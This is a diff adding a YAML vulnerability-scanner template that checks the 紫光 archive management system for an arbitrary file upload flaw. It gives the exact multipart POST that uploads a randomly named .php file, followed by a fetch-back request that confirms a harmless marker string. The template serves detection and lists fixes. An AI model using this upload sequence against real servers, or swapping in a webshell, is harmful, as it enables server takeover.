@@ -1,0 +1,102 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-1328
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /System/WorkFlow/upload.html?token=5117e82385cef4c12547fdd4c028b97a1-1
+    Headers: 'Content-Type: multipart/form-data; boundary=vow8ojiofbpypwih3t3i'
+    PostData: |-
+      --vow8ojiofbpypwih3t3i
+      Content-Disposition: form-data; name="userID"
+
+      admin
+      --vow8ojiofbpypwih3t3i
+      Content-Disposition: form-data; name="fondsid"
+
+      1
+      --vow8ojiofbpypwih3t3i
+      Content-Disposition: form-data; name="comid"
+
+      1
+      --vow8ojiofbpypwih3t3i
+      Content-Disposition: form-data; name="token"
+
+      affe447f075bac53a7e568e833391e67
+      --vow8ojiofbpypwih3t3i
+      Content-Disposition: form-data; name="Filedata"; filename="$fn.php"
+      Content-Type: multipart/form-data
+
+
+      TSSECHOPROBE7361
+      --vow8ojiofbpypwih3t3i--
+    AdditionalParams: $fn=tss{{randAlpha:6}}
+    Remark: 第1步：上传随机名探测文件（内容为无害标记串，非 webshell）
+    ExecuteCondition: ""
+  - Method: GET
+    Url: /$up
+    Headers: ""
+    PostData: ""
+    AdditionalParams: |-
+      $p=regexExtract(GetRespBody(0), [\w/.-]*$fn\.[a-z0-9]{2,4})
+      $up=trimLeft($p, /)
+    Remark: 第2步：从上传响应中提取文件路径并回读，验证标记串
+    ExecuteCondition: isNotEmpty($up)
+MatchRules:
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains
+    Content: TSSECHOPROBE7361
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 60
+Author: TestSecScan
+CweId: CWE-434
+CvssScore: "9.8"
+Fingerprint: ""
+Lang:
+  - php
+Tags:
+  - upload
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 紫光档案管理系统WorkFlow存在任意文件上传漏洞
+    Description: |-
+      紫光电子档案管理系统是一款专业的电子档案管理软件，旨在帮助企业实现高效、便捷的档案管理。系统具有强大的文件存储、检索和共享功能，能够提供全面的档案管理解决方案。同时，紫光电子档案管理系统还拥有智能化的分类和归档功能，可以自动识别文件类型和属性，实现快速分类和高效管理。用户只需简单操作，就能轻松实现对各类电子档案的整理、查询和备份，极大提升了工作效率和信息安全性。紫光档案管理系统WorkFlow存在任意文件上传漏洞，攻击者可通过该漏洞获取服务器权限。
+      两步回读验证：第 1 步上传随机文件名的无害标记文件（内容 TSSECHOPROBE7361，非 webshell）；第 2 步从上传响应中提取文件路径（提取不到则终止，不发送回读请求），回读验证标记串。
+      服务端重命名上传文件、响应不包含文件路径或禁止脚本扩展解析时漏报。上传内容为无害探测标记，非 webshell。
+      扫描时发送上述探测请求，当响应中出现所述特征时即判定存在该漏洞；未出现则视为不存在或已修复。
+    Solution: 对上传文件做扩展名与内容白名单校验；存储目录与执行权限隔离；升级官方修复版本。
+    AffectedProducts: app.name="紫光档案管理系统"
+  en:
+    Name: Univism Arbitrary File Upload (Fetch-back Verify)
+    Description: |-
+      Two-step fetch-back: step 1 uploads a harmless marker file with a random name (content TSSECHOPROBE7361, no webshell); step 2 extracts the upload path from the response (stops early when absent) and reads it back to confirm the marker.
+      Misses when the server renames uploads, the response omits the path, or script extensions are blocked. The upload content is a harmless probe marker, not a webshell.
+    Solution: Whitelist-validate uploaded file extensions and content; isolate storage from execution; upgrade to the official fixed version.
+    AffectedProducts: Univism
+PocType: yaml
+AddTime: 2026-09-29T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
